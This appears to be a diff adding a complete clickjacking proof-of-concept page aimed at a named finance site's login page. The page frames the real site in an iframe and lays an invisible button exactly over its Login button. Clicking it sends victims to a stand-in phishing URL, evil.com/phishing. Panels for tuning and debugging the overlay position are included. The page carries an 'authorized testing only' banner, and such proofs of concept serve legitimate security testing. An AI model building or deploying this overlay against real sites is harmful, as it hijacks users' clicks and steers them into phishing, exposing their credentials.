@@ -1,0 +1,547 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RTree Finance - Login (Clickjacking PoC)</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background: #0a0e27;
+            overflow: hidden;
+        }
+
+        /* Warning Banner (Bottom) */
+        .warning {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 12px;
+            text-align: center;
+            font-size: 13px;
+            font-weight: 600;
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            z-index: 10000;
+            box-shadow: 0 -2px 10px rgba(0, 0, 0, 0.2);
+            border-top: 2px solid rgba(255, 255, 255, 0.2);
+        }
+
+        /* RTree site iframe */
+        #rtree-iframe {
+            width: 100vw;
+            height: calc(100vh - 0px);
+            border: none;
+            position: absolute;
+            top: 0;
+            left: 0;
+            z-index: 1;
+            opacity: 1;
+            pointer-events: auto;
+        }
+
+        /* Malicious overlay - button over Login Button */
+        .attack-overlay {
+            position: fixed;
+            z-index: 9999;
+            /* Exact position of Login button in RTree Finance */
+            top: 400px; /* Exact position from top - for login page */
+            left: 50%;
+            transform: translateX(-50%);
+            width: 320px; /* Width of Login button */
+            height: 50px; /* Height of Login button */
+            background: transparent !important;
+            border: none !important;
+            cursor: pointer;
+            transition: none;
+            pointer-events: auto;
+            opacity: 0; /* Completely invisible */
+        }
+
+        /* Debug mode for displaying overlay */
+        .attack-overlay.debug-mode {
+            opacity: 1 !important;
+            border: 2px solid red !important;
+            background: rgba(255, 0, 0, 0.2) !important;
+        }
+
+        /* Completely invisible button over Login */
+        .hidden-button {
+            width: 100%;
+            height: 100%;
+            background: transparent !important;
+            border: none !important;
+            cursor: pointer;
+            border-radius: 8px;
+            outline: none !important;
+            padding: 0;
+            margin: 0;
+        }
+
+        /* Hover effect (only for debug mode) */
+        .attack-overlay.debug-mode:hover {
+            background: rgba(255, 0, 0, 0.3) !important;
+            border: 2px solid #ff0000 !important;
+        }
+
+        /* Debug Info */
+        .debug-info {
+            position: fixed;
+            bottom: 60px;
+            left: 20px;
+            background: rgba(0, 0, 0, 0.9);
+            color: #0f0;
+            padding: 15px;
+            border-radius: 8px;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            z-index: 10001;
+            max-width: 400px;
+            border: 1px solid #0f0;
+            backdrop-filter: blur(10px);
+        }
+
+        .debug-toggle {
+            position: fixed;
+            bottom: 320px;
+            left: 20px;
+            background: rgba(0, 0, 0, 0.8);
+            color: white;
+            border: 1px solid #667eea;
+            padding: 8px 12px;
+            border-radius: 5px;
+            cursor: pointer;
+            z-index: 10002;
+            font-size: 12px;
+        }
+
+        .debug-toggle:hover {
+            background: rgba(102, 126, 234, 0.3);
+        }
+
+        .debug-info h4 {
+            color: #ff0;
+            margin-bottom: 10px;
+        }
+
+        .debug-info ul {
+            list-style: none;
+            margin-left: 0;
+        }
+
+        .debug-info li {
+            margin: 5px 0;
+            padding-right: 10px;
+        }
+
+        .debug-info .status {
+            display: inline-block;
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            margin-left: 5px;
+        }
+
+        .status.active {
+            background: #0f0;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+
+        /* Config panel */
+        .config-panel {
+            position: fixed;
+            top: 50px;
+            right: 20px;
+            background: rgba(0, 0, 0, 0.9);
+            color: white;
+            padding: 20px;
+            border-radius: 10px;
+            border: 2px solid #667eea;
+            z-index: 10002;
+            width: 320px;
+            display: none;
+        }
+
+        .config-panel.active {
+            display: block;
+        }
+
+        .config-panel h3 {
+            color: #667eea;
+            margin-bottom: 15px;
+            font-size: 16px;
+        }
+
+        .config-panel label {
+            display: block;
+            margin: 10px 0 5px 0;
+            font-size: 12px;
+            color: #aaa;
+        }
+
+        .config-panel input, .config-panel select {
+            width: 100%;
+            padding: 8px;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 5px;
+            color: white;
+            font-size: 12px;
+        }
+
+        .config-panel button {
+            width: 100%;
+            padding: 10px;
+            margin-top: 10px;
+            background: #667eea;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: 600;
+        }
+
+        .toggle-config {
+            position: fixed;
+            top: 60px;
+            right: 20px;
+            background: rgba(0, 0, 0, 0.8);
+            color: white;
+            border: 1px solid #667eea;
+            padding: 8px 12px;
+            border-radius: 5px;
+            cursor: pointer;
+            z-index: 10003;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Warning Banner (Bottom) -->
+    <div class="warning">
+        ⚠️ PoC EDUCATIONAL - Only for Authorized Security Testing
+    </div>
+
+    <!-- RTree Site in iframe -->
+    <iframe 
+        id="rtree-iframe" 
+        src="https://www.rtreefinance.com/login" 
+        title="RTree Finance Login"
+        allow="clipboard-read; clipboard-write">
+    </iframe>
+
+    <!-- Overlay Button on Login - Completely invisible -->
+    <div class="attack-overlay" id="attackOverlay">
+        <button class="hidden-button" onclick="redirectToEvil()" id="overlayButton" title=""></button>
+    </div>
+
+    <!-- Debug Info -->
+    <div class="debug-info" id="debugInfo">
+        <h4>🔍 Clickjacking PoC Status</h4>
+        <ul>
+            <li>
+                Target: <span id="targetStatus">https://www.rtreefinance.com/login</span>
+                <span class="status active" id="targetStatusDot"></span>
+            </li>
+            <li>
+                Overlay: <span id="overlayStatus">Positioned on Login button</span>
+                <span class="status active" id="overlayStatusDot"></span>
+            </li>
+            <li>
+                Redirect URL: <span id="redirectStatus">evil.com</span>
+            </li>
+            <li id="clickStatus" style="color: #ff0;">
+                ⚠️ Click on Login button to trigger redirect
+            </li>
+        </ul>
+    </div>
+
+    <!-- Config Panel -->
+    <button class="toggle-config" onclick="toggleConfig()">⚙️ Config</button>
+    
+    <!-- Debug Mode Toggle -->
+    <button class="debug-toggle" onclick="toggleDebugMode()" id="debugToggle">🔍 Debug Mode: OFF</button>
+    
+    <div class="config-panel" id="configPanel">
+        <h3>⚙️ PoC Configuration</h3>
+        
+        <label for="targetPage">Target Page:</label>
+        <select id="targetPage" onchange="changeTargetPage()">
+            <option value="login">Login Page</option>
+            <option value="home">Home Page</option>
+        </select>
+        
+        <label for="targetUrl">Target URL:</label>
+        <input type="text" id="targetUrl" value="https://www.rtreefinance.com/login">
+        
+        <label for="redirectUrl">Redirect to (Evil Site):</label>
+        <input type="text" id="redirectUrl" value="https://evil.com/phishing">
+        
+        <label for="overlayTop">Overlay Position (Top px):</label>
+        <input type="number" id="overlayTop" value="400" onchange="updateOverlayPosition()" step="1">
+        
+        <label for="overlayLeft">Overlay Position (Left % - center):</label>
+        <input type="number" id="overlayLeft" value="50" onchange="updateOverlayPosition()" step="1">
+        
+        <label for="overlayWidth">Overlay Width (px):</label>
+        <input type="number" id="overlayWidth" value="320" onchange="updateOverlayPosition()" step="1">
+        
+        <label for="overlayHeight">Overlay Height (px):</label>
+        <input type="number" id="overlayHeight" value="50" onchange="updateOverlayPosition()" step="1">
+        
+        <div style="margin-top: 15px; padding: 10px; background: rgba(102, 101, 221, 0.1); border-radius: 5px; font-size: 11px; color: #aaa;">
+            💡 <strong>Tip:</strong> Enable Debug Mode to see the exact overlay position on the Login button
+        </div>
+        
+        <label>
+            <input type="checkbox" id="waitForLoad" checked> 
+            Wait for full page load
+        </label>
+        
+        <button onclick="reloadIframe()">🔄 Reload Target</button>
+        <button onclick="toggleConfig()">✖️ Close</button>
+    </div>
+
+    <script>
+        // Configuration
+        let config = {
+            targetUrl: 'https://www.rtreefinance.com/login',
+            redirectUrl: 'https://evil.com/phishing',
+            overlayTop: 400,
+            overlayLeft: 50,  // percentage for center alignment
+            overlayWidth: 320,
+            overlayHeight: 50,
+            debugMode: false,
+            waitForLoad: true,
+            currentPage: 'login'
+        };
+
+        // Log function
+        function log(message, type = 'info') {
+            console.log(`[${type.toUpperCase()}] ${message}`);
+            const clickStatus = document.getElementById('clickStatus');
+            if (clickStatus) {
+                clickStatus.innerHTML = `<span style="color: #0f0;">✓</span> ${message}`;
+            }
+        }
+
+        // Change target page
+        function changeTargetPage() {
+            const select = document.getElementById('targetPage');
+            const targetUrl = document.getElementById('targetUrl');
+            
+            if (select.value === 'login') {
+                targetUrl.value = 'https://www.rtreefinance.com/login';
+                config.targetUrl = 'https://www.rtreefinance.com/login';
+                config.currentPage = 'login';
+                config.overlayTop = 400; // Position for login page
+                document.getElementById('overlayTop').value = 400;
+            } else {
+                targetUrl.value = 'https://www.rtreefinance.com';
+                config.targetUrl = 'https://www.rtreefinance.com';
+                config.currentPage = 'home';
+                config.overlayTop = 80; // Position for home page
+                document.getElementById('overlayTop').value = 80;
+            }
+            
+            updateOverlayPosition();
+            reloadIframe();
+        }
+
+        // Redirect function - Main attack
+        function redirectToEvil() {
+            const redirectUrl = document.getElementById('redirectUrl')?.value || config.redirectUrl;
+            
+            log(`🚀 Attack triggered! Redirecting to: ${redirectUrl}`, 'attack');
+            
+            // In real attack, redirect happens here
+            // Show warning for PoC demonstration
+            if (confirm(`⚠️ PoC: Redirecting to ${redirectUrl}\n\nClick OK to proceed with redirect.`)) {
+                window.location.href = redirectUrl;
+                log(`✅ Redirected to: ${redirectUrl}`, 'success');
+            } else {
+                log('❌ Redirect cancelled by user', 'warning');
+            }
+        }
+
+        // Toggle debug mode
+        function toggleDebugMode() {
+            config.debugMode = !config.debugMode;
+            const overlay = document.getElementById('attackOverlay');
+            const toggleBtn = document.getElementById('debugToggle');
+            
+            if (config.debugMode) {
+                overlay.classList.add('debug-mode');
+                toggleBtn.textContent = '🔍 Debug Mode: ON';
+                toggleBtn.style.background = 'rgba(255, 0, 0, 0.3)';
+                log('🔍 Debug mode activated - Overlay visible (red border)', 'info');
+                log('📍 Use this to align overlay with Login button', 'info');
+            } else {
+                overlay.classList.remove('debug-mode');
+                toggleBtn.textContent = '🔍 Debug Mode: OFF';
+                toggleBtn.style.background = 'rgba(0, 0, 0, 0.8)';
+                log('🔍 Debug mode deactivated - Overlay invisible', 'info');
+            }
+        }
+
+        // Update overlay position
+        function updateOverlayPosition() {
+            const overlay = document.getElementById('attackOverlay');
+            const top = document.getElementById('overlayTop')?.value || config.overlayTop;
+            const left = document.getElementById('overlayLeft')?.value || config.overlayLeft;
+            const width = document.getElementById('overlayWidth')?.value || config.overlayWidth;
+            const height = document.getElementById('overlayHeight')?.value || config.overlayHeight;
+            
+            overlay.style.top = `${top}px`;
+            overlay.style.left = `${left}%`;
+            overlay.style.transform = `translateX(-50%)`;
+            overlay.style.width = `${width}px`;
+            overlay.style.height = `${height}px`;
+            
+            config.overlayTop = parseInt(top);
+            config.overlayLeft = parseInt(left);
+            config.overlayWidth = parseInt(width);
+            config.overlayHeight = parseInt(height);
+            
+            // Ensure overlay is invisible unless in debug mode
+            if (!config.debugMode) {
+                overlay.style.opacity = '0';
+                overlay.style.background = 'transparent';
+                overlay.style.border = 'none';
+            }
+            
+            log(`📍 Overlay position updated: top=${top}px, left=${left}%, size=${width}x${height}px`, 'info');
+            log('✅ Overlay is INVISIBLE (enable Debug Mode to see)', 'success');
+        }
+
+        // Reload iframe
+        function reloadIframe() {
+            const targetUrl = document.getElementById('targetUrl')?.value || config.targetUrl;
+            const iframe = document.getElementById('rtree-iframe');
+            const waitForLoad = document.getElementById('waitForLoad')?.checked || config.waitForLoad;
+            
+            log(`🔄 Reloading target: ${targetUrl}`, 'info');
+            log(`⏳ Wait for load: ${waitForLoad ? 'Yes' : 'No'}`, 'info');
+            
+            iframe.src = 'about:blank';
+            
+            setTimeout(() => {
+                iframe.src = targetUrl;
+                config.targetUrl = targetUrl;
+                document.getElementById('targetStatus').textContent = targetUrl;
+                
+                if (waitForLoad) {
+                    iframe.onload = function() {
+                        log('✅ RTree site loaded in iframe', 'success');
+                        setTimeout(() => {
+                            log('⏳ Waiting for Login button to render...', 'info');
+                            updateOverlayPosition();
+                        }, 3000);
+                    };
+                }
+            }, 500);
+        }
+
+        // Toggle config panel
+        function toggleConfig() {
+            const panel = document.getElementById('configPanel');
+            panel.classList.toggle('active');
+        }
+
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            log('✅ PoC initialized', 'success');
+            log('📋 Target: https://www.rtreefinance.com/login', 'info');
+            log('🎯 Overlay positioned on Login button', 'info');
+            log('⚠️ Click on Login to trigger redirect', 'warning');
+            
+            updateOverlayPosition();
+            
+            const redirectStatus = document.getElementById('redirectStatus');
+            const redirectInput = document.getElementById('redirectUrl');
+            if (redirectInput) {
+                redirectInput.addEventListener('input', function(e) {
+                    redirectStatus.textContent = e.target.value || 'evil.com';
+                    config.redirectUrl = e.target.value || 'https://evil.com/phishing';
+                });
+            }
+            
+            const iframe = document.getElementById('rtree-iframe');
+            iframe.addEventListener('load', function() {
+                log('✅ RTree site loaded in iframe', 'success');
+                document.getElementById('targetStatusDot').classList.add('active');
+                
+                if (config.waitForLoad) {
+                    log('⏳ Waiting for Login button to fully render...', 'info');
+                    setTimeout(() => {
+                        updateOverlayPosition();
+                        log('✅ Overlay positioned on Login button', 'success');
+                        log('💡 Turn on Debug Mode to verify position', 'info');
+                    }, 3000);
+                } else {
+                    updateOverlayPosition();
+                }
+            });
+            
+            iframe.addEventListener('error', function() {
+                log('❌ Error loading RTree site - Check X-Frame-Options', 'error');
+                document.getElementById('targetStatusDot').style.background = '#f00';
+                document.getElementById('targetStatusDot').classList.remove('active');
+            });
+            
+            const waitForLoadCheckbox = document.getElementById('waitForLoad');
+            if (waitForLoadCheckbox) {
+                waitForLoadCheckbox.checked = config.waitForLoad;
+                waitForLoadCheckbox.addEventListener('change', function(e) {
+                    config.waitForLoad = e.target.checked;
+                    log(`⏳ Wait for load: ${e.target.checked ? 'Enabled' : 'Disabled'}`, 'info');
+                });
+            }
+            
+            document.addEventListener('keydown', function(e) {
+                if (e.ctrlKey && e.key === 'k') {
+                    e.preventDefault();
+                    toggleConfig();
+                }
+                if (e.key === 'Escape') {
+                    const panel = document.getElementById('configPanel');
+                    if (panel.classList.contains('active')) {
+                        panel.classList.remove('active');
+                    }
+                }
+            });
+            
+            console.log('%c⚠️ Clickjacking PoC Active - RTree Finance', 'color: red; font-size: 20px; font-weight: bold;');
+            console.log('%cTarget: https://www.rtreefinance.com/login', 'color: cyan; font-size: 14px;');
+            console.log('%cOverlay: Positioned on Login button (INVISIBLE)', 'color: yellow; font-size: 14px;');
+            console.log('%cRedirect: evil.com/phishing', 'color: #0f0; font-size: 14px;');
+            
+            const overlay = document.getElementById('attackOverlay');
+            if (overlay && !config.debugMode) {
+                overlay.style.opacity = '0';
+                overlay.style.background = 'transparent';
+                overlay.style.border = 'none';
+            }
+        });
+
+        document.addEventListener('click', function(e) {
+            if (e.target.closest('#attackOverlay')) {
+                log('🖱️ Overlay button clicked', 'info');
+            }
+        });
+    </script>
+</body>
+</html>
+
